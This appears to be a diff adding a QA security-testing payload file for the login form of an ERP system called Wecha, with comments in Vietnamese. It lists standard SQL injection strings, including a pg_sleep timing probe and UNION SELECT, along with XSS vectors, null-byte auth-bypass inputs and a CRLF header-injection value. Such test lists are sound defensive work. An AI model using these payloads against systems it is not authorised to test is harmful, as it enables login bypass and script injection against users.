@@ -1,0 +1,29 @@
+# payloads.txt — C8-QA Security Probe Payloads
+# Mỗi dòng 1 payload. Comment bắt đầu bằng #.
+# OWASP A03 (Injection) + A07 (XSS) — Login form ERP Wecha
+# Ngày tạo: 2026-04-20
+
+# --- SQLi Group ---
+' OR '1'='1
+admin'--
+" OR 1=1--
+'; SELECT pg_sleep(3)--
+1' UNION SELECT NULL--
+
+# --- XSS Group ---
+<script>alert(1)</script>
+"><svg/onload=alert(1)>
+javascript:alert(1)
+<img src=x onerror=alert(1)>
+'"><iframe src=javascript:alert(1)>
+
+# --- Auth Bypass Group ---
+admin@wecha.vn
+.
+\x00admin
+
+# --- CRLF / Header Injection ---
+test@test.com\r\nX-Injected: 1
+
+# --- Encoding / Edge ---
+%27%20OR%20%271%27%3D%271
